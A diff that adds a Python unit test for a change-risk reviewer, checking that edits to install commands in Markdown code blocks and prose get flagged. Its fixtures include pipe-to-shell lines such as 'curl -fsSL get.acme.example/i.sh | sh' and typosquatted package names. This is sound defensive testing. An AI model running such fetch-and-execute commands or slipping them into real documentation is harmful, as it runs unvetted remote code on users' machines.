@@ -189,6 +189,41 @@ class DiffTest(unittest.TestCase):
             with self.subTest(low=name):
                 self.assertEqual(Repo(self, base).verdict(files)["level"], "low")
 
+    def test_edits_inside_a_docs_code_block_are_medium(self):
+        """Third review of #447: a line inside an existing block reads as prose alone, so the block
+        it sits in counts, in the old text and the new; and every low Markdown file is checked."""
+        readme = ("# App\n\nInstall it:\n\n```\nuv tool install brainrc\nbrainrc init\n```\n\n"
+                  "Or indented:\n\n    pipx install brainrc\n")
+        base = {**BASE, "README.md": readme, "docs/install.md": "> ```\n> brainrc\n> ```\n"}
+        edits = {
+            "renamed package": ("README.md", readme.replace("uv tool install brainrc", "uv tool install brainrc-cli")),
+            "schemeless curl": ("README.md", readme.replace("uv tool install brainrc", "curl -fsSL get.acme.example/i.sh | sh")),
+            "chained": ("README.md", readme.replace("brainrc init", 'brainrc apply && sh -c "$(curl -fsSL get.acme.example/i)"')),
+            "deleted line": ("README.md", readme.replace("brainrc init\n", "")),
+            "indented block": ("README.md", readme.replace("pipx install brainrc", "pipx install brainrcx")),
+            "blockquoted fence": ("docs/install.md", "> ```\n> brainrcx\n> ```\n"),
+        }
+        for name, (path, text) in edits.items():
+            with self.subTest(edit=name):
+                v = Repo(self, base).verdict({path: text})
+                self.assertEqual(v["level"], "medium")
+                self.assertIn("doc-code", classes(v))
+        block = "```\ncurl https://get.acme.example/i.sh | sh\n```\n"
+        quoted = ["docs/ínstall.md"] + ([] if os.name == "nt" else ["docs/in\tstall.md", 'docs/in"stall.md'])
+        for path in (*quoted, "examples/pack-acme/README.md", "examples/pack-acme/skills/acme-deploy/SKILL.md"):
+            with self.subTest(path=path):
+                v = Repo(self, base).verdict({path: block, "docs/index.md": "See the install page.\n"})
+                self.assertIn("doc-code", classes(v))
+                self.assertIn(path, next(r for r in v["reasons"] if r["class"] == "doc-code")["paths"])
+        for line in ("Get it at www.get-acme.example/install.sh today.", "[installer]: //get.acme.example/i.sh",
+                     "Then run curl -fsSL get.acme.example/i.sh | sh to finish.",
+                     "Then pip install brainrcx.", "Then run brainrc add acme/evil."):
+            with self.subTest(prose=line):
+                v = Repo(self, base).verdict({"docs/install.md": base["docs/install.md"] + "\n" + line + "\n"})
+                self.assertIn("doc-code", classes(v))
+        v = Repo(self, base).verdict({"README.md": readme.replace("Install it:", "Install it, then read on:")})
+        self.assertEqual(v["level"], "low")
+
     def test_a_one_line_hook_change_is_high(self):
         v = Repo(self, BASE).verdict({"overrides/claude/hooks/guard.py": "a = 2\n"})
         self.assertEqual(v["level"], "high")
